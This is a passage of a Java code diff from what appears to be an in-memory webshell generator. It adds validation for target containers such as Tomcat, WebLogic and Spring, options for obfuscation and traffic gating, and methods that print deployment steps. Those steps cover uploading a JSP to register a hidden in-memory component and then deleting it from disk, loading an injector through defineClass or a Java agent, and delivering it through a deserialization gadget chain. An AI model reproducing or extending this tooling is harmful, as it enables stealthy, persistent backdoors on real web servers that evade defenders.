+            return "listener".equals(component) || "filter".equals(component) || "servlet".equals(component)
+                    || "raw_websocket".equals(component);
+        }
+        if ("weblogic".equals(container)) {
+            return "listener".equals(component) || "jakarta_listener".equals(component)
+                    || "filter".equals(component) || "jakarta_filter".equals(component)
+                    || "servlet".equals(component) || "jakarta_servlet".equals(component)
+                    || "raw_websocket".equals(component) || "jakarta_raw_websocket".equals(component);
+        }
+        if ("glassfish".equals(container) || "tongweb".equals(container)
+                || "bes".equals(container) || "inforsuite".equals(container)) {
+            return "listener".equals(component) || "jakarta_listener".equals(component)
+                    || "filter".equals(component) || "jakarta_filter".equals(component)
+                    || "valve".equals(component) || "jakarta_valve".equals(component)
+                    || "agent_filter_chain".equals(component) || "catalina_agent_context_valve".equals(component)
+                    || "raw_websocket".equals(component) || "jakarta_raw_websocket".equals(component);
+        }
+        return false;
+    }
+
+    private static boolean isRawWebSocketComponent(String component) {
+        String comp = canonicalComponent(component);
+        return "raw_websocket".equals(comp) || "jakarta_raw_websocket".equals(comp);
+    }
+
+    private static boolean isStandaloneComponent(String component) {
+        String comp = canonicalComponent(component);
+        return "servlet".equals(comp) || "jakarta_servlet".equals(comp)
+                || "spring_controller".equals(comp) || "spring_jakarta_controller".equals(comp);
+    }
+
+    private static String normalizeUrlPattern(String component, String urlPattern) {
+        String comp = canonicalComponent(component);
+        String pat = urlPattern == null ? "" : urlPattern.trim();
+        if ("servlet".equals(comp) || "jakarta_servlet".equals(comp)
+                || "spring_controller".equals(comp) || "spring_jakarta_controller".equals(comp)
+                || "struts2_action".equals(comp)
+                || "spring_webflux_handler_method".equals(comp) || "spring_webflux_handler_function".equals(comp)
+                || "raw_websocket".equals(comp) || "jakarta_raw_websocket".equals(comp)) {
+            if (pat.isEmpty() || "/*".equals(pat)) {
+                return isRawWebSocketComponent(comp) ? "/ws" : "/noone";
+            }
+            return pat.startsWith("/") ? pat : "/" + pat;
+        }
+        return pat.isEmpty() ? "/*" : pat;
+    }
+
+    private static boolean trafficProfileHasNonBodyMatch(CliRequest.TrafficProfile profile) {
+        if (profile == null || profile.request == null || profile.request.match == null) {
+            return false;
+        }
+        for (CliRequest.TrafficRule rule : profile.request.match) {
+            if (rule == null || rule.location == null) {
+                continue;
+            }
+            String loc = rule.location.trim().toLowerCase(Locale.ROOT);
+            if ("header".equals(loc) || "query".equals(loc) || "cookie".equals(loc) || "path".equals(loc)) {
+                return true;
+            }
+        }
+        return false;
+    }
+
+    private static void validateTrafficMatch(String component, String mode, String name) {
+        boolean standalone = isStandaloneComponent(component);
+        if ("none".equals(mode)) {
+            if (!standalone) {
+                throw new IllegalArgumentException("traffic_match.mode=none is only allowed for standalone components (servlet, jakarta_servlet, spring_controller, spring_jakarta_controller)");
+            }
+            return;
+        }
+        if (!"header".equals(mode) && !"req_param".equals(mode)) {
+            throw new IllegalArgumentException("unsupported traffic_match.mode: " + mode);
+        }
+        if (name == null || name.isEmpty()) {
+            throw new IllegalArgumentException("traffic_match.name is required for mode " + mode);
+        }
+    }
+
+    private static void validateCapabilityCombination(CliRequest req) {
+        String container = canonicalContainer(req.container);
+        String component = canonicalComponent(valueOrEmpty(req.component));
+        String packer = normalizePacker(req.packer);
+        if (!("tomcat".equals(container) || "spring_mvc".equals(container) || "spring_webflux".equals(container)
+                || "jetty".equals(container) || "jetty5".equals(container) || "undertow".equals(container)
+                || "jboss".equals(container) || "resin".equals(container) || "resin2".equals(container)
+                || "weblogic".equals(container) || "websphere".equals(container) || "glassfish".equals(container)
+                || "tongweb".equals(container) || "bes".equals(container) || "inforsuite".equals(container)
+                || "apusic".equals(container) || "xxljob".equals(container) || "struts2".equals(container))) {
+            throw new IllegalArgumentException("unsupported_combination container=" + container);
+        }
+        if (!packer.matches("^[A-Za-z0-9]+$")) {
+            throw new IllegalArgumentException("unsupported_combination packer=" + valueOrEmpty(req.packer));
+        }
+        if (req.targetJdk != 0 && req.targetJdk != 6 && req.targetJdk != 8
+                && req.targetJdk != 11 && req.targetJdk != 17 && req.targetJdk != 21) {
+            throw new IllegalArgumentException("unsupported_combination target_jdk=" + req.targetJdk);
+        }
+        if (!supportsComponent(container, component)) {
+            throw new IllegalArgumentException("unsupported_combination container=" + container + " component=" + component);
+        }
+    }
+
+    private static boolean isServletShellType(String component) {
+        return "filter".equals(component) || "jakarta_filter".equals(component)
+                || "listener".equals(component) || "jakarta_listener".equals(component)
+                || "servlet".equals(component) || "jakarta_servlet".equals(component)
+                || "valve".equals(component) || "jakarta_valve".equals(component)
+                || "agent_filter_chain".equals(component) || "catalina_agent_context_valve".equals(component)
+                || "raw_websocket".equals(component) || "jakarta_raw_websocket".equals(component);
+    }
+
+    private static void validateGenerationOptions(CliRequest req) {
+        String helper = valueOrEmpty(req.injectorHelperClassName).trim();
+        if (!helper.isEmpty() && !helper.matches("^[A-Za-z_$][A-Za-z0-9_$]*(\\.[A-Za-z_$][A-Za-z0-9_$]*)*$")) {
+            throw new IllegalArgumentException("invalid injector_helper_class_name: must be a valid Java FQCN");
+        }
+        if (req.obfuscationScope != null && !req.obfuscationScope.trim().isEmpty()) {
+            try {
+                ObfuscationScope.valueOf(req.obfuscationScope.trim().toUpperCase(Locale.ROOT));
+            } catch (IllegalArgumentException ex) {
+                throw new IllegalArgumentException("unsupported obfuscation_scope: " + req.obfuscationScope);
+            }
+        }
+        if (req.serverVersion != null && req.serverVersion.length() > 128) {
+            throw new IllegalArgumentException("server_version is too long");
+        }
+    }
+
+    private static void validateTrafficProfile(CliRequest.TrafficProfile profile, String component, CliRequest.TrafficMatch legacyMatch) {
+        if (profile.request == null || profile.response == null) {
+            throw new IllegalArgumentException("invalid traffic_profile: request and response are required");
+        }
+        String method = valueOrDefault(profile.request.method, "POST").toUpperCase(Locale.ROOT);
+        if (!("GET".equals(method) || "POST".equals(method) || "PUT".equals(method) || "PATCH".equals(method))) {
+            throw new IllegalArgumentException("unsupported_combination request.method=" + method);
+        }
+        String encoding = valueOrDefault(profile.request.encoding, "raw").toLowerCase(Locale.ROOT);
+        String responseEncoding = valueOrDefault(profile.response.encoding, "raw").toLowerCase(Locale.ROOT);
+        validateEncoding(encoding, "request");
+        validateEncoding(responseEncoding, "response");
+        if (profile.request.match != null) {
+            for (CliRequest.TrafficRule rule : profile.request.match) {
+                if (rule == null) throw new IllegalArgumentException("unsupported_combination traffic_profile.match=null");
+                String location = valueOrEmpty(rule.location).trim().toLowerCase(Locale.ROOT);
+                String op = valueOrDefault(rule.op, "exact").toLowerCase(Locale.ROOT);
+                if (!("header".equals(location) || "query".equals(location) || "cookie".equals(location)
+                        || "content_type".equals(location) || "path".equals(location))) {
+                    throw new IllegalArgumentException("unsupported_combination match.location=" + location);
+                }
+                if (!("exact".equals(op) || "prefix".equals(op) || "contains".equals(op) || "exists".equals(op))) {
+                    throw new IllegalArgumentException("unsupported_combination match.op=" + op);
+                }
+                if (("header".equals(location) || "query".equals(location) || "cookie".equals(location))
+                        && valueOrEmpty(rule.name).trim().isEmpty()) {
+                    throw new IllegalArgumentException("unsupported_combination match.name is required");
+                }
+                if ("exists".equals(op) && !valueOrEmpty(rule.value).isEmpty()) {
+                    throw new IllegalArgumentException("unsupported_combination match.exists value must be empty");
+                }
+            }
+        }
+        if (profile.request.carrier == null || profile.response.carrier == null) {
+            throw new IllegalArgumentException("invalid traffic_profile: carriers are required");
+        }
+        if ("GET".equals(method) && isBodyCarrier(profile.request.carrier.type)
+                && !isRawWebSocketComponent(component)) {
+            throw new IllegalArgumentException("unsupported_combination GET request body carrier");
+        }
+        validateCarrier(profile.request.carrier.type, encoding, true);
+        validateCarrier(profile.response.carrier.type, responseEncoding, false);
+        validateCarrierField(profile.request.carrier, true);
+        validateCarrierField(profile.response.carrier, false);
+        if (profile.response.statusCode < 0 || profile.response.statusCode > 599
+                || (profile.response.statusCode != 0 && profile.response.statusCode < 100)) {
+            throw new IllegalArgumentException("unsupported_combination response.status_code=" + profile.response.statusCode);
+        }
+        if (profile.response.fallbackStatus < 0 || profile.response.fallbackStatus > 599
+                || (profile.response.fallbackStatus != 0 && profile.response.fallbackStatus < 100)) {
+            throw new IllegalArgumentException("unsupported_combination response.fallback_status=" + profile.response.fallbackStatus);
+        }
+        validateTemplate(profile.request.carrier, true);
+        validateTemplate(profile.response.carrier, false);
+    }
+
+    private static boolean isBodyCarrier(String carrier) {
+        String type = valueOrDefault(carrier, "raw_body").toLowerCase(Locale.ROOT);
+        return "raw_body".equals(type) || "template".equals(type)
+                || "form_field".equals(type) || "multipart_field".equals(type);
+    }
+
+    private static void validateTemplate(CliRequest.Carrier carrier, boolean request) {
+        if (carrier == null || !"template".equalsIgnoreCase(valueOrDefault(carrier.type, "raw_body"))) return;
+        String template = valueOrEmpty(carrier.template);
+        if (template.indexOf("{{payload}}") < 0 || template.indexOf("{{payload}}") != template.lastIndexOf("{{payload}}")) {
+            throw new IllegalArgumentException("unsupported_combination " + (request ? "request" : "response") + ".template must contain one {{payload}}");
+        }
+        if (carrier.leftAnchor != null && carrier.leftAnchor.indexOf("{{") >= 0) {
+            throw new IllegalArgumentException("unsupported_combination template.left_anchor contains placeholder");
+        }
+        if (carrier.rightAnchor != null && carrier.rightAnchor.indexOf("{{") >= 0) {
+            throw new IllegalArgumentException("unsupported_combination template.right_anchor contains placeholder");
+        }
+        if (!request) {
+            for (String token : new String[]{"{{timestamp}}", "{{timestamp_ms}}", "{{uuid}}", "{{rand_hex:"}) {
+                if (template.indexOf(token) >= 0) {
+                    throw new IllegalArgumentException("unsupported_combination response.template dynamic placeholder");
+                }
+            }
+        }
+    }
+
+    private static void validateCarrierField(CliRequest.Carrier carrier, boolean request) {
+        String type = valueOrDefault(carrier.type, "raw_body").toLowerCase(Locale.ROOT);
+        boolean needsField = "form_field".equals(type) || "multipart_field".equals(type)
+                || "header".equals(type) || "cookie".equals(type) || "query".equals(type);
+        if (needsField && valueOrEmpty(carrier.fieldName).trim().isEmpty()) {
+            throw new IllegalArgumentException("unsupported_combination " + (request ? "request" : "response") + ".carrier.field_name is required");
+        }
+        if (!request && !("raw_body".equals(type) || "template".equals(type) || "header".equals(type) || "cookie".equals(type))) {
+            throw new IllegalArgumentException("unsupported_combination response.carrier.type=" + type);
+        }
+    }
+
+    private static void validateEncoding(String encoding, String side) {
+        if (!("raw".equals(encoding) || "base64".equals(encoding) || "base64url".equals(encoding) || "hex".equals(encoding))) {
+            throw new IllegalArgumentException("unsupported_combination " + side + ".encoding=" + encoding);
+        }
+    }
+
+    private static void validateCarrier(String carrier, String encoding, boolean request) {
+        String type = valueOrDefault(carrier, "raw_body").toLowerCase(Locale.ROOT);
+        if (!("raw_body".equals(type) || "template".equals(type) || "form_field".equals(type)
+                || "multipart_field".equals(type) || "header".equals(type) || "cookie".equals(type) || "query".equals(type))) {
+            throw new IllegalArgumentException("unsupported_combination carrier.type=" + type);
+        }
+        if (!request && !("raw_body".equals(type) || "template".equals(type) || "header".equals(type) || "cookie".equals(type))) {
+            throw new IllegalArgumentException("unsupported_combination response.carrier.type=" + type);
+        }
+        if (("template".equals(type) || "form_field".equals(type) || "header".equals(type) || "cookie".equals(type) || "query".equals(type))
+                && "raw".equals(encoding)) {
+            throw new IllegalArgumentException("unsupported_combination carrier encoding raw");
+        }
+    }
+
+    private static String valueOrEmpty(String value) {
+        return value == null ? "" : value;
+    }
+
+
+    private static String valueOrDefault(String value, String fallback) {
+        return value == null || value.trim().isEmpty() ? fallback : value.trim();
+    }
+
+    private static String[] flattenRules(CliRequest.TrafficRule[] rules) {
+        if (rules == null || rules.length == 0) return new String[0];
+        String[] out = new String[rules.length * 4];
+        for (int i = 0; i < rules.length; i++) {
+            CliRequest.TrafficRule rule = rules[i];
+            out[i * 4] = rule == null ? "" : valueOrEmpty(rule.location);
+            out[i * 4 + 1] = rule == null ? "" : valueOrEmpty(rule.name);
+            out[i * 4 + 2] = rule == null ? "exact" : valueOrDefault(rule.op, "exact");
+            out[i * 4 + 3] = rule == null ? "" : valueOrEmpty(rule.value);
+        }
+        return out;
+    }
+
+    private static String[] flattenHeaders(java.util.Map<String, String> headers) {
+        return flattenMap(headers);
+    }
+
+    private static String[] flattenMap(Map<String, String> values) {
+        if (values == null || values.isEmpty()) return new String[0];
+        List<String> keys = new ArrayList<>(values.keySet());
+        Collections.sort(keys);
+        String[] out = new String[keys.size() * 2];
+        int i = 0;
+        for (String key : keys) {
+            out[i++] = valueOrEmpty(key);
+            out[i++] = valueOrEmpty(values.get(key));
+        }
+        return out;
+    }
+
+    private static boolean hasHeader(java.util.Map<String, String> headers, String expected) {
+        if (headers == null) return false;
+        for (String key : headers.keySet()) if (expected.equalsIgnoreCase(key)) return true;
+        return false;
+    }
+
+    private static int maxEncodedRequestBytes(CliRequest.RequestSpec request) {
+        String encoding = valueOrDefault(request.encoding, "raw").toLowerCase(Locale.ROOT);
+        int max = 5 * 1024 * 1024;
+        if ("base64".equals(encoding) || "base64url".equals(encoding)) max = 7 * 1024 * 1024;
+        if ("hex".equals(encoding)) max = 12 * 1024 * 1024;
+        return max;
+    }
+
+    private static String deterministicClassName(String container, String componentType) {
+        String c = capitalize(container.replace("_", ""));
+        return "com.noone.gen.NoOne" + c + componentType;
+    }
+
+    private static String capitalize(String s) {
+        if (s == null || s.isEmpty()) {
+            return "";
+        }
+        return Character.toUpperCase(s.charAt(0)) + s.substring(1);
+    }
+
+    private static String simpleName(String fqcn) {
+        int idx = fqcn.lastIndexOf('.');
+        return idx >= 0 ? fqcn.substring(idx + 1) : fqcn;
+    }
+
+    private static String buildDeployGuide(CliRequest req, String componentType, int targetJdk, String packer, String urlPattern,
+                                           String mode, String name, String value, MemShellResult result) {
+        StringBuilder sb = new StringBuilder();
+        sb.append("Target: ").append(req.container).append(" / ").append(componentType)
+                .append(" (JDK ").append(targetJdk).append(")\n");
+        sb.append("Packer: ").append(packer).append("\n");
+        sb.append("Connector Class: ").append(result.getShellClassName()).append("\n");
+        sb.append("Injector Class: ").append(result.getInjectorClassName()).append("\n");
+        String component = canonicalComponent(req.component);
+        if ("filter".equals(component) || "jakarta_filter".equals(component)
+                || "servlet".equals(component) || "jakarta_servlet".equals(component)
+                || "spring_controller".equals(component) || "spring_jakarta_controller".equals(component)
+                || "struts2_action".equals(component)
+                || "spring_webflux_handler_method".equals(component)
+                || "spring_webflux_handler_function".equals(component)
+                || "raw_websocket".equals(component) || "jakarta_raw_websocket".equals(component)) {
+            sb.append("URL Pattern: ").append(urlPattern).append("\n");
+        }
+        if ("header".equals(mode)) {
+            sb.append("Traffic Gate: HTTP Header ").append(name).append(" contains ").append(value).append("\n");
+        } else if ("req_param".equals(mode)) {
+            sb.append("Traffic Gate: URL Query ?").append(name).append("=").append(value).append("\n");
+        } else {
+            sb.append("Traffic Gate: none\n");
+        }
+        if ("jsp".equals(packer) || "JSP".equals(packer) || packer.contains("JSP")) {
+            sb.append("Deploy: Upload the generated ")
+                    .append(packer.contains("JSPX") ? ".jspx" : ".jsp")
+                    .append(" into the web root and request it once via HTTP GET to register the in-memory component, then remove the file from disk.");
+        } else if ("class".equals(packer)) {
+            sb.append("Deploy: Load the generated Injector .class bytes into the target JVM and instantiate its no-arg constructor.");
+        } else {
+            sb.append("Deploy: ").append(deployInstruction(packer));
+        }
+        return sb.toString();
+    }
+
+    private static String deployInstruction(String packer) {
+        if ("base64".equals(packer) || Packers.DefaultBase64.equals(packer)) {
+            return "Base64-decode and load the Injector class via ClassLoader.defineClass() and instantiate it (newInstance()) in the target JVM.";
+        }
+        if (Packers.Base64URLEncoded.equals(packer)) {
+            return "Base64URL-decode and load the Injector class via ClassLoader.defineClass() and instantiate it (newInstance()) in the target JVM.";
+        }
+        if (Packers.GzipBase64.equals(packer)) {
+            return "Base64-decode and GZIP-decompress the payload, then load the Injector class via ClassLoader.defineClass() and instantiate it (newInstance()) in the target JVM.";
+        }
+        if (Packers.FilelessAgent.equals(packer)) {
+            return "Load the generated bootstrap class into the target JVM and invoke its agent entry point.";
+        }
+        if (Packers.AgentJar.equals(packer) || Packers.AgentJarWithJDKAttacher.equals(packer)
+                || Packers.AgentJarWithJREAttacher.equals(packer)) {
+            return "Attach the generated agent JAR with the JDK or JRE attacher, or start the target JVM with -javaagent.";
+        }
+        if (PackerRegistry.getInstance().get(packer) instanceof JarPacker) {
+            return "Place the generated JAR on the target classpath and trigger the Injector class loading.";
+        }
+        if (packer.contains("JavaCommons") || packer.contains("Hessian")) {
+            return "Send the serialized payload to the target deserialization sink; the gadget chain defines and instantiates the Injector.";
+        }
+        return "Submit the payload through the runtime that consumes the selected packer format, then instantiate the Injector.";
+    }
+
+    private static String buildRollbackGuide(CliRequest req, String componentType, String packer, MemShellResult result) {
+        StringBuilder sb = new StringBuilder();
+        int step = 1;
+        if ("jsp".equals(packer) || "JSP".equals(packer) || packer.contains("JSP")) {
+            sb.append(step++).append(". Remove the uploaded ")
+                    .append(packer.contains("JSPX") ? ".jspx" : ".jsp")
+                    .append(" file from the web root immediately after injection.\n");
+        } else if ("class".equals(packer)) {
+            sb.append(step++).append(". Discard the generated Injector .class payload.\n");
+        } else if (PackerRegistry.getInstance().get(packer) instanceof JarPacker) {
+            sb.append(step++).append(". Remove the deployed JAR or detach the agent from the target JVM.\n");
+        } else if (Packers.FilelessAgent.equals(packer)) {
+            sb.append(step++).append(". Remove the delivered bootstrap class and detach the agent from the target JVM.\n");
+        } else if (packer.contains("JavaCommons") || packer.contains("Hessian")) {
+            sb.append(step++).append(". Remove the serialized payload from its transport.\n");
+        } else {
+            sb.append(step++).append(". Remove the delivered payload from its transport.\n");
+        }
+        sb.append(step).append(". Unregister ").append(result.getShellClassName())
+                .append(" from the ").append(req.container).append(" ").append(componentType)
+                .append(" registry or restart the application container to clear all in-memory components.");
+        return sb.toString();
+    }
+
+    private static byte[] loadConnectorBytes() throws Exception {
+        try (InputStream is = Main.class.getResourceAsStream(CONNECTOR_RESOURCE)) {
+            if (is == null) {
+                throw new IllegalStateException("missing embedded connector resource: " + CONNECTOR_RESOURCE);
+            }
+            return readAll(is, 256 * 1024);
+        }
+    }
+
+    private static String loadConnectorSha256() {
+        try (InputStream is = Main.class.getResourceAsStream(CONNECTOR_SHA256_RESOURCE)) {
+            if (is == null) {
+                return "";
+            }
+            return new String(readAll(is, 1024), StandardCharsets.UTF_8).trim();
+        } catch (Exception e) {
+            return "";
+        }
+    }
+
+    private static byte[] readAll(InputStream is, int maxBytes) throws Exception {
+        ByteArrayOutputStream out = new ByteArrayOutputStream();
+        byte[] buf = new byte[4096];
+        int total = 0;
+        int n;
+        while ((n = is.read(buf)) != -1) {
+            total += n;
+            if (total > maxBytes) {
+                throw new IllegalArgumentException("input exceeds max size of " + maxBytes + " bytes");
+            }
+            out.write(buf, 0, n);
+        }
+        return out.toByteArray();
+    }
+
+    private static String sha256Hex(byte[] data) throws Exception {
+        MessageDigest md = MessageDigest.getInstance("SHA-256");
+        byte[] digest = md.digest(data);
+        StringBuilder sb = new StringBuilder(digest.length * 2);
+        for (byte b : digest) {
+            sb.append(Character.forDigit((b >> 4) & 0xF, 16));
+            sb.append(Character.forDigit(b & 0xF, 16));
+        }
+        return sb.toString();
+    }
+
+    static String redactSecrets(String message, String pskHex, String rawInput) {
+        if (message == null || message.isEmpty()) {
+            return "";
+        }
+        String sanitized = replaceIgnoreCase(message, pskHex, "[REDACTED]");
+        if (rawInput != null && !rawInput.isEmpty()) {
+            Matcher fieldMatcher = PSK_FIELD_PATTERN.matcher(rawInput);
+            while (fieldMatcher.find()) {
+                String extracted = fieldMatcher.group(2);
+                if (extracted != null && !extracted.isEmpty()) {
+                    sanitized = replaceIgnoreCase(sanitized, extracted, "[REDACTED]");
+                }
+            }
+            Matcher hexMatcher = HEX64_PATTERN.matcher(rawInput);
+            while (hexMatcher.find()) {
+                sanitized = replaceIgnoreCase(sanitized, hexMatcher.group(), "[REDACTED]");
+            }
+        }
+        sanitized = PSK_FIELD_PATTERN.matcher(sanitized).replaceAll("$1[REDACTED]");
+        return sanitized;
+    }
+
+    private static String replaceIgnoreCase(String text, String secret, String replacement) {
+        if (text == null || secret == null || secret.isEmpty()) {
+            return text;
+        }
+        return Pattern.compile(Pattern.quote(secret), Pattern.CASE_INSENSITIVE)
+                .matcher(text)
+                .replaceAll(Matcher.quoteReplacement(replacement));
+    }
+
+    private static void fail(String message) {
+        System.err.println("{\"error\":" + GSON.toJson(message) + "}");
+        System.exit(1);
+    }
+}
